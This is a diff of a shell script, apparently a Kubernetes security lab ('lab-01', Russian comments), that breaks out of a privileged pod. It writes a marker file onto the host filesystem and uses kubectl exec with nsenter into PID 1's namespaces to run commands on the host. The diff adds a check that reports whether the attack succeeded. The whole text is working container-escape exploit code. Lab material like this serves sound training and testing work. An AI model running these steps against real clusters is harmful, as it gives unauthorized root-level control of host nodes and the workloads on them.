@@ -15,4 +15,6 @@ echo "== 3. Пишем файл прямо в файловую систему н
 run kubectl -n $NS exec $POD -- sh -c 'echo "owned by lab-01" > /host/tmp/lab01-pwned'
 
 echo "== 4. Уходим в пространства имён PID 1 хоста (nsenter)"
-run kubectl -n $NS exec $POD -- nsenter -t 1 -m -u -i -n -p -- sh -c 'hostname; ls /tmp/lab01-pwned'
+OUT4="$(run kubectl -n $NS exec $POD -- nsenter -t 1 -m -u -i -n -p -- sh -c 'hostname; ls /tmp/lab01-pwned' 2>&1)"
+echo "$OUT4"
+if echo "$OUT4" | grep -q '^/tmp/lab01-pwned$'; then echo "ATTACK-RESULT: success"; else echo "ATTACK-RESULT: failed"; fi
